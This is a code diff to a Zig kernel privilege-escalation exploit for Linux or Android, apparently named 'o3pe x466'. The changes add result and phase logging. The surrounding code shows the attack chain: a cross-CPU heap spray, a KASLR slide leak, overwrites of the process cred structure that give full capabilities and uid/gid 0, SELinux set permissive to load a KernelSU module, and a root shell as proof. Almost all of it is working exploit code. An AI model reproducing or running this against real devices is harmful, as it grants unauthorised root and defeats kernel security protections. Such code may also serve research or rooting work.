@@ -90,6 +90,16 @@ fn sprayDetectAllCpus(payload: *const [target.DGRAM_LEN]u8, aff: u64) !u32 {
     return total;
 }
 
+fn holdOk(reason: []const u8) noreturn {
+    log.event("kind=result status=ok reason={s}", .{reason});
+    hold(reason);
+}
+
+fn holdFail(reason: []const u8) noreturn {
+    log.event("kind=result status=fail reason={s}", .{reason});
+    hold(reason);
+}
+
 fn hold(reason: []const u8) noreturn {
     ignoreStopSignals();
     log.print("[QUARANTINE] reason={s}\n", .{reason});
@@ -108,13 +118,17 @@ fn hold(reason: []const u8) noreturn {
 
 fn die(reason: []const u8) noreturn {
     log.print("[-] {s}\n", .{reason});
+    log.event("kind=result status=fail reason={s}", .{reason});
     trace.cleanup();
+    log.event("kind=exit code=1", .{});
     sys.exitGroup(1);
 }
 
 fn dieErr(what: []const u8, e: anyerror) noreturn {
     log.print("[-] {s}: {s}\n", .{ what, @errorName(e) });
+    log.event("kind=result status=fail reason={s}: {s}", .{ what, @errorName(e) });
     trace.cleanup();
+    log.event("kind=exit code=1", .{});
     sys.exitGroup(1);
 }
 
@@ -353,13 +367,19 @@ fn runCheck() noreturn {
     const pid = sys.fork() catch |e| dieErr("fork failed", e);
     if (pid > 0) {
         var wst: i32 = 0;
-        _ = sys.wait4(pid, &wst, 0) catch sys.exitGroup(1);
+        _ = sys.wait4(pid, &wst, 0) catch {
+            log.event("kind=result status=fail reason=parent_wait_failed", .{});
+            log.event("kind=exit code=1", .{});
+            sys.exitGroup(1);
+        };
         trace.cleanup();
         sys.exitGroup(waitExitCode(wst));
     }
     const cred = waitCred(fork_tid) catch |e| dieErr("prepare_creds probe did not yield a cred pointer", e);
     log.print("[*] CHECK_OK cred={x}\n", .{cred});
+    log.event("kind=result status=ok reason=check", .{});
     trace.cleanup();
+    log.event("kind=exit code=0", .{});
     sys.exitGroup(0);
 }
 
@@ -369,6 +389,8 @@ fn runCheck() noreturn {
 
 pub fn main() void {
     ignoreStopSignals();
+    const is_check = argIs("check");
+    log.event("kind=start profile=143466 mode={s}", .{if (is_check) "check" else "full"});
     log.print("[*] o3pe x466 start uid={d} euid={d} gid={d} tid={d} pid={d}\n", .{
         sys.getuid(), sys.geteuid(), sys.getgid(), sys.gettid(), sys.getpid(),
     });
@@ -390,7 +412,7 @@ pub fn main() void {
         log.print("\n", .{});
     }
 
-    if (argIs("check")) runCheck();
+    if (is_check) runCheck();
 
     // ---- 1. tracefs ----
     trace.setup() catch |e| dieErr("tracefs setup failed", e);
@@ -405,7 +427,11 @@ pub fn main() void {
         // wait4 so adb shell / `tee` stays attached to the child's stderr
         // instead of closing the pipe as soon as the parent exits.
         var wst: i32 = 0;
-        _ = sys.wait4(pid, &wst, 0) catch sys.exitGroup(1);
+        _ = sys.wait4(pid, &wst, 0) catch {
+            log.event("kind=result status=fail reason=parent_wait_failed", .{});
+            log.event("kind=exit code=1", .{});
+            sys.exitGroup(1);
+        };
         sys.exitGroup(waitExitCode(wst));
     }
     const cred = waitCred(fork_tid) catch |e| dieErr("prepare_creds probe did not yield a cred pointer", e);
@@ -501,16 +527,16 @@ pub fn main() void {
     // ---- 6. spray detection payload (every CPU's PCP order-3 list) ----
     g_uds.init() catch |e| {
         log.print("[!] uds init failed: {s}\n", .{@errorName(e)});
-        hold("uds init failed");
+        holdFail("uds init failed");
     };
     skb.buildDetectPayload(&g_det_payload) catch |e| {
         log.print("[!] buildDetectPayload failed: {s}\n", .{@errorName(e)});
-        hold("buildDetectPayload failed");
+        holdFail("buildDetectPayload failed");
     };
-    if (g_uds.used == 0) hold("detect spray failed (no uds pairs)");
+    if (g_uds.used == 0) holdFail("detect spray failed (no uds pairs)");
     const det_sent = sprayDetectAllCpus(&g_det_payload, aff) catch |e| {
         log.print("[!] detect spray failed: {s}\n", .{@errorName(e)});
-        hold("detect spray failed");
+        holdFail("detect spray failed");
     };
     log.print("[*] detect spray datagrams={d}\n", .{det_sent});
 
@@ -564,23 +590,23 @@ pub fn main() void {
             }
         }
     }
-    if (!hit) hold("no marker hit");
+    if (!hit) holdFail("no marker hit");
 
     // ---- 8. validate oracle / compute slide + page base ----
-    if (hit_rec.ip < target.LINK_INET6_CLEANUP_SOCK) hold("u6 ip below link base");
+    if (hit_rec.ip < target.LINK_INET6_CLEANUP_SOCK) holdFail("u6 ip below link base");
     const slide = hit_rec.ip - target.LINK_INET6_CLEANUP_SOCK;
     if ((slide & (target.SLIDE_ALIGN - 1)) != 0 or slide >= target.SLIDE_MAX) {
         log.print("[!] bad slide={x} ip={x}\n", .{ slide, hit_rec.ip });
-        hold("bad slide");
+        holdFail("bad slide");
     }
     const slot = skb.slotOf(hit_rec.np) orelse {
         log.print("[!] np={x} does not match 0xa00/0x980 geometry\n", .{hit_rec.np});
-        hold("np geometry mismatch");
+        holdFail("np geometry mismatch");
     };
-    if (hit_rec.cpu >= 4) hold("u6 record cpu out of range");
+    if (hit_rec.cpu >= 4) holdFail("u6 record cpu out of range");
     if (hit_rec.cpu != cpu) {
         log.print("[!] u6 record cpu={d}, pinned cpu={d} (adapting)\n", .{ hit_rec.cpu, cpu });
-        if (pco[hit_rec.cpu] == 0) hold("no pcoff for u6 cpu");
+        if (pco[hit_rec.cpu] == 0) holdFail("no pcoff for u6 cpu");
         cpu = hit_rec.cpu;
         sys.schedSetAffinity(0, cpu) catch {};
     }
@@ -604,12 +630,14 @@ pub fn main() void {
         }
     }
     log.print("[*] pool={d}\n", .{g_pool_n});
-    if (g_pool_n < 16) hold("pool too small");
+    if (g_pool_n < 16) holdFail("pool too small");
 
+    log.event("kind=phase name=oracle slide={x}", .{g_slide});
+    log.event("kind=phase name=write", .{});
     // ---- 10. caps ----
     var st = status.read() catch |e| {
         log.print("[!] read /proc/self/status failed: {s}\n", .{@errorName(e)});
-        hold("read /proc/self/status failed");
+        holdFail("read /proc/self/status failed");
     };
     log.print("[*] before: uid={d} euid={d} gid={d} CapPrm={x} CapEff={x}\n", .{
         st.uid[0], st.uid[1], st.gid[0], st.cap_prm, st.cap_eff,
@@ -625,14 +653,14 @@ pub fn main() void {
     for (cap_words) |w| {
         if (w.old == 0xffffffff) continue;
         const amt: u32 = w.old +% 1; // new = old - (old+1) = 0xffffffff
-        if (amt == 0 or amt > 0x7ffff) hold("cap amount out of range");
+        if (amt == 0 or amt > 0x7ffff) holdFail("cap amount out of range");
         writeVerified(cred + w.off, amt) catch |e| {
             log.print("[!] cap write off={x} failed: {s}\n", .{ w.off, @errorName(e) });
-            hold("cap write failed");
+            holdFail("cap write failed");
         };
         const st2 = status.read() catch |e| {
             log.print("[!] read status after cap write failed: {s}\n", .{@errorName(e)});
-            hold("read status after cap write failed");
+            holdFail("read status after cap write failed");
         };
         const ok = switch (w.which) {
             0 => @as(u32, @truncate(st2.cap_prm)) == 0xffffffff,
@@ -642,15 +670,15 @@ pub fn main() void {
         };
         if (!ok) {
             log.print("[!] cap word off={x} did not take effect (CapPrm={x} CapEff={x})\n", .{ w.off, st2.cap_prm, st2.cap_eff });
-            hold("cap write verification failed");
+            holdFail("cap write verification failed");
         }
     }
     st = status.read() catch |e| {
         log.print("[!] read status after caps failed: {s}\n", .{@errorName(e)});
-        hold("read status failed (caps)");
+        holdFail("read status failed (caps)");
     };
     log.print("[*] after caps: CapPrm={x} CapEff={x} pool={d}\n", .{ st.cap_prm, st.cap_eff, g_pool_n });
-    if (st.cap_prm != 0xffffffffffffffff or st.cap_eff != 0xffffffffffffffff) hold("caps not fully set");
+    if (st.cap_prm != 0xffffffffffffffff or st.cap_eff != 0xffffffffffffffff) holdFail("caps not fully set");
 
     // ---- 11. uid / gid fields -> 0 ----
     const IdWord = struct { off: u64, old: u32, name: []const u8, sel: u8, is_gid: bool };
@@ -666,25 +694,25 @@ pub fn main() void {
     };
     for (id_words) |w| {
         if (w.old == 0) continue;
-        if (w.old > 0x7ffff) hold("id amount out of range");
+        if (w.old > 0x7ffff) holdFail("id amount out of range");
         writeVerified(cred + w.off, w.old) catch |e| {
             log.print("[!] id write {s} off={x} failed: {s}\n", .{ w.name, w.off, @errorName(e) });
-            hold("id write failed");
+            holdFail("id write failed");
         };
         const st2 = status.read() catch |e| {
             log.print("[!] read status after id write failed: {s}\n", .{@errorName(e)});
-            hold("read status after id write failed");
+            holdFail("read status after id write failed");
         };
         const now: u32 = if (!w.is_gid) st2.uid[w.sel] else st2.gid[w.sel];
         if (now != 0) {
             log.print("[!] id field {s} did not become 0 (now={d})\n", .{ w.name, now });
-            hold("id write verification failed");
+            holdFail("id write verification failed");
         }
     }
 
     st = status.read() catch |e| {
         log.print("[!] read status (final) failed: {s}\n", .{@errorName(e)});
-        hold("read status failed (final)");
+        holdFail("read status failed (final)");
     };
     log.print("[*] final: uid={d} euid={d} gid={d} egid={d} CapPrm={x} CapEff={x} pool_left={d}\n", .{
         sys.getuid(), sys.geteuid(), sys.getgid(), sys.getegid(), st.cap_prm, st.cap_eff, g_pool_n,
@@ -693,7 +721,7 @@ pub fn main() void {
         (st.cap_eff & status.CAP_FULL_MASK) != status.CAP_FULL_MASK or
         (st.cap_prm & status.CAP_FULL_MASK) != status.CAP_FULL_MASK)
     {
-        hold("rootproof status mismatch");
+        holdFail("rootproof status mismatch");
     }
     log.print("[ROOTPROOF] uid=0 euid=0 gid=0 egid=0 CapEff={x}\n", .{st.cap_eff});
 
@@ -714,7 +742,7 @@ pub fn main() void {
     {
         const stb = status.read() catch |e| {
             log.print("[!] read status (bset) failed: {s}\n", .{@errorName(e)});
-            hold("read status failed (bset)");
+            holdFail("read status failed (bset)");
         };
         if (stb.cap_bnd != 0xffffffffffffffff) {
             subtractToAllOnes(cred + target.CRED_CAP_BSET, @truncate(stb.cap_bnd)) catch |e| {
@@ -725,12 +753,13 @@ pub fn main() void {
             };
             const stb2 = status.read() catch |e| {
                 log.print("[!] read status (bset result) failed: {s}\n", .{@errorName(e)});
-                hold("read status failed (bset result)");
+                holdFail("read status failed (bset result)");
             };
             log.print("[+] CAP_BSET: {x} -> {x} pool_left={d}\n", .{ stb.cap_bnd, stb2.cap_bnd, g_pool_n });
         }
     }
 
+    log.event("kind=phase name=module", .{});
     // ---- 11.7 load KernelSU LKM (generic symbol rebinding) ----------------
     // SELinux is made permissive only around finit_module (it is only needed
     // for the kernel_load_module check), as late as possible and skipped when
@@ -797,6 +826,7 @@ pub fn main() void {
     }
 
     // ---- 12. exec a child shell as proof, then hold forever ----
+    log.event("kind=phase name=verify", .{});
     runShellProof();
-    hold("rootproof done");
+    holdOk("rootproof done");
 }
